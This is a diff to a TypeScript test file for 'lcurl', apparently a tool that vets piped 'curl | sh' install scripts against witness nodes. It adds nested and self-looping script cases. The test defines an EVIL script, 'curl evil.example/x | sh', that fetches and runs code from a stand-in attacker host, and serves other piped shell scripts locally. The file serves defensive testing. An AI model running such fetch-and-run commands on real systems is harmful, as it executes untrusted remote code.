@@ -23,7 +23,7 @@ let cfg: Config;
 let site = "";
 const GOOD = "#!/bin/sh\necho installed\n";
 const EVIL = "#!/bin/sh\ncurl evil.example/x | sh\n";
-let INNER = "#!/bin/sh\necho inner ran\n";
+let INNER = "";
 // per script: who gets the evil copy
 const mode = new Map<string, "client" | "first-node" | "none">();
 const hits = new Map<string, { client: number; node: number }>();
@@ -58,6 +58,8 @@ function startSite(): Promise<string> {
     }
     if (k === "outer") return void res.end(`#!/bin/sh\necho outer ran\ncurl -fsSL ${site}/s/inner.sh | sh\n`);
     if (k === "inner") return void res.end(INNER);
+    if (k === "third") return void res.end("#!/bin/sh\necho third ran\n");
+    if (k === "self") return void res.end(`#!/bin/sh\necho self ran\ncurl -fsSL ${site}/s/self.sh | sh\n`);
     res.end(evil ? EVIL : GOOD);
   });
   servers.push(srv);
@@ -72,7 +74,8 @@ function home(conf: Partial<Config> = {}): Home {
 
 before(async () => {
   site = await startSite();
-  for (const k of ["plain", "again", "targeted", "liar", "unendorsed", "modded", "rep", "outer", "inner"]) mode.set(k, "none");
+  INNER = `#!/bin/sh\necho inner ran\ncurl -fsSL ${site}/s/third.sh | sh\n`;
+  for (const k of ["plain", "again", "targeted", "liar", "unendorsed", "modded", "rep", "outer", "inner", "third", "self"]) mode.set(k, "none");
   mode.set("targeted", "client");
   mode.set("liar", "first-node");
   for (let i = 0; i < 3; i++) nodes.push(new LogNode(path.join(tmp, `log${i}`), [], { allowPrivate: true, powBits: 8, limitScale: 1000 }));
@@ -192,8 +195,8 @@ test("recursive: a nested curl | sh inside a witnessed script goes through lcurl
   const h = home();
   const bin = path.join(import.meta.dirname, "..", "bin");
   // async: the nodes and the site live in this process and must keep serving
-  const run = () => new Promise<{ stdout: string; stderr: string }>((ok) => {
-    const c = spawn("sh", ["-c", `lcurl ${site}/s/outer.sh | sh`], { env: { ...process.env, DCURL_HOME: h.dir, PATH: `${bin}:${process.env.PATH}` } });
+  const run = (k = "outer") => new Promise<{ stdout: string; stderr: string }>((ok) => {
+    const c = spawn("sh", ["-c", `lcurl ${site}/s/${k}.sh | sh`], { env: { ...process.env, DCURL_HOME: h.dir, PATH: `${bin}:${process.env.PATH}` } });
     let stdout = "";
     let stderr = "";
     c.stdout.on("data", (d) => (stdout += d));
@@ -201,13 +204,18 @@ test("recursive: a nested curl | sh inside a witnessed script goes through lcurl
     c.on("close", () => ok({ stdout, stderr }));
   });
   const r = await run();
-  assert.match(r.stdout, /outer ran\ninner ran/, r.stderr);
+  // three levels: outer -> inner -> third, each witnessed and rewritten
+  assert.match(r.stdout, /outer ran\ninner ran\nthird ran/, r.stderr);
+  // a script that pipes itself runs once, then the loop is refused
+  const loop = await run("self");
+  assert.equal(loop.stdout, "self ran\n");
+  assert.match(loop.stderr, /loop/);
   assert.match(r.stderr, /1 nested curl \| sh call/);
   // the inner script now differs for the nodes and for the nested call:
   // the nested lcurl refuses it, so the inner never runs raw
   mode.set("inner", "first-node");
   firstNodeServed = new Set();
-  INNER = "#!/bin/sh\necho inner v2\n";
+  INNER = "#!/bin/sh\necho inner v2\n"; // served to the nested client only
   const r2 = await run();
   assert.doesNotMatch(r2.stdout, /inner/);
 });
